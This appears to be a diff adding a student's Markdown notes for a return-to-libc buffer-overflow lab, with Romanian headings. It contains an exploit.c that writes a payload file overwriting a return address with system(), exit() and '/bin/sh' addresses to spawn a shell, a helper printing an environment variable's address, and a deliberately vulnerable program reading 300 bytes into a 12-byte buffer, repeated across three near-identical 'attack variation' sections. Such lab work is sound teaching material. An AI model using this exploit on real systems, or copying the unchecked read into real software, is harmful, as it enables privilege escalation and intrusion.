@@ -1,0 +1,245 @@
+## Cod C inainte de variatii atac
+
+# exploit.c
+
+/* exploit.c */
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+int main(int argc, char **argv)
+{
+	char buf[40];
+	FILE *badfile;
+	badfile = fopen("./badfile", "w");
+
+	/* Trebuie sa decideti adresele si valorile pentru X, Y, Z.
+	Ordinea urmatoarelor trei instructiuni nu implica ordinea lui X, Y, Z.
+	De fapt, am amestecat intentionat ordinea. */
+
+	int offsetEIP = 24; // return address offset
+
+	*(long *) &buf[offsetEIP] = 0xb7e42da0 ; // system() 0xb7e42da0
+	*(long *) &buf[offsetEIP + 4] = 0xb7e369d0 ; // exit() 0xb7e369d0
+	*(long *) &buf[offsetEIP + 8] = 0xbffffe1c ; // "/bin/sh" 0xbffffe1c 
+
+	fwrite(buf, sizeof(buf), 1, badfile);
+	fclose(badfile);
+}
+
+# mshadr.c
+
+/* mshadr.c */
+#include <stdio.h>
+void main(){
+	char* shell = (char*)getenv("MYSHELL");
+	if (shell)
+		printf("  Value: %s | Address: 0x%x\n", shell, (unsigned int)shell);
+}
+
+# retlib.c
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+/* Changing this size will change the layout of the stack.
+* Instructors can change this value each year, so students
+* won’t be able to use the solutions from the past.
+* Suggested value: between 0 and 200 (cannot exceed 300, or
+* the program won’t have a buffer-overflow problem). */
+
+#ifndef BUF_SIZE
+#define BUF_SIZE 12
+#endif
+
+int bof(FILE *badfile)
+{
+	char buffer[BUF_SIZE];
+
+	/* The following statement has a buffer overflow problem */
+	fread(buffer, sizeof(char), 300, badfile);
+	return 1;
+}
+
+int main(int argc, char **argv)
+{
+	FILE *badfile;
+
+	/* Change the size of the dummy array to randomize the parameters
+	for this lab. Need to use the array at least once */
+	char dummy[BUF_SIZE*5]; memset(dummy, 0, BUF_SIZE*5);
+
+	badfile = fopen("badfile", "r");
+	bof(badfile);
+
+	printf("Returned Properly\n");
+
+	fclose(badfile);
+	return 1;
+}
+
+## Cod C variatie atac 1
+
+# exploit.c
+
+/* exploit.c */
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+int main(int argc, char **argv)
+{
+	char buf[40];
+	FILE *badfile;
+	badfile = fopen("./badfile", "w");
+
+	/* Trebuie sa decideti adresele si valorile pentru X, Y, Z.
+	Ordinea urmatoarelor trei instructiuni nu implica ordinea lui X, Y, Z.
+	De fapt, am amestecat intentionat ordinea. */
+
+	int offsetEIP = 24; // return address offset
+
+	*(long *) &buf[offsetEIP] = 0xb7e42da0 ; // system() 0xb7e42da0
+	//*(long *) &buf[offsetEIP + 4] = 0xb7e369d0 ; // exit() 0xb7e369d0
+	*(long *) &buf[offsetEIP + 8] = 0xbffffe1c ; // "/bin/sh" 0xbffffe1c 
+
+	fwrite(buf, sizeof(buf), 1, badfile);
+	fclose(badfile);
+}
+
+# mshadr.c
+
+/* mshadr.c */
+#include <stdio.h>
+void main(){
+	char* shell = (char*)getenv("MYSHELL");
+	if (shell)
+		printf("  Value: %s | Address: 0x%x\n", shell, (unsigned int)shell);
+}
+
+# retlib.c
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+/* Changing this size will change the layout of the stack.
+* Instructors can change this value each year, so students
+* won’t be able to use the solutions from the past.
+* Suggested value: between 0 and 200 (cannot exceed 300, or
+* the program won’t have a buffer-overflow problem). */
+
+#ifndef BUF_SIZE
+#define BUF_SIZE 12
+#endif
+
+int bof(FILE *badfile)
+{
+	char buffer[BUF_SIZE];
+
+	/* The following statement has a buffer overflow problem */
+	fread(buffer, sizeof(char), 300, badfile);
+	return 1;
+}
+
+int main(int argc, char **argv)
+{
+	FILE *badfile;
+
+	/* Change the size of the dummy array to randomize the parameters
+	for this lab. Need to use the array at least once */
+	char dummy[BUF_SIZE*5]; memset(dummy, 0, BUF_SIZE*5);
+
+	badfile = fopen("badfile", "r");
+	bof(badfile);
+
+	printf("Returned Properly\n");
+
+	fclose(badfile);
+	return 1;
+}
+
+## Cod C variatie atac 2
+
+/* exploit.c */
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+int main(int argc, char **argv)
+{
+	char buf[40];
+	FILE *badfile;
+	badfile = fopen("./badfile", "w");
+
+	/* Trebuie sa decideti adresele si valorile pentru X, Y, Z.
+	Ordinea urmatoarelor trei instructiuni nu implica ordinea lui X, Y, Z.
+	De fapt, am amestecat intentionat ordinea. */
+
+	int offsetEIP = 24; // return address offset
+
+	*(long *) &buf[offsetEIP] = 0xb7e42da0 ; // system() 0xb7e42da0
+	//*(long *) &buf[offsetEIP + 4] = 0xb7e369d0 ; // exit() 0xb7e369d0
+	*(long *) &buf[offsetEIP + 8] = 0xbffffe1c ; // "/bin/sh" 0xbffffe1c 
+
+	fwrite(buf, sizeof(buf), 1, badfile);
+	fclose(badfile);
+}
+
+# mshadr.c
+
+/* mshadr.c */
+#include <stdio.h>
+void main(){
+	char* shell = (char*)getenv("MYSHELL");
+	if (shell)
+		printf("  Value: %s | Address: 0x%x\n", shell, (unsigned int)shell);
+}
+
+# newretlib.c
+
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+
+/* Changing this size will change the layout of the stack.
+* Instructors can change this value each year, so students
+* won’t be able to use the solutions from the past.
+* Suggested value: between 0 and 200 (cannot exceed 300, or
+* the program won’t have a buffer-overflow problem). */
+
+#ifndef BUF_SIZE
+#define BUF_SIZE 12
+#endif
+
+int bof(FILE *badfile)
+{
+	char buffer[BUF_SIZE];
+
+	/* The following statement has a buffer overflow problem */
+	fread(buffer, sizeof(char), 300, badfile);
+	return 1;
+}
+
+int main(int argc, char **argv)
+{
+	FILE *badfile;
+
+	/* Change the size of the dummy array to randomize the parameters
+	for this lab. Need to use the array at least once */
+	char dummy[BUF_SIZE*5]; memset(dummy, 0, BUF_SIZE*5);
+
+	badfile = fopen("badfile", "r");
+	bof(badfile);
+
+	printf("Returned Properly\n");
+
+	fclose(badfile);
+	return 1;
+}
+
+
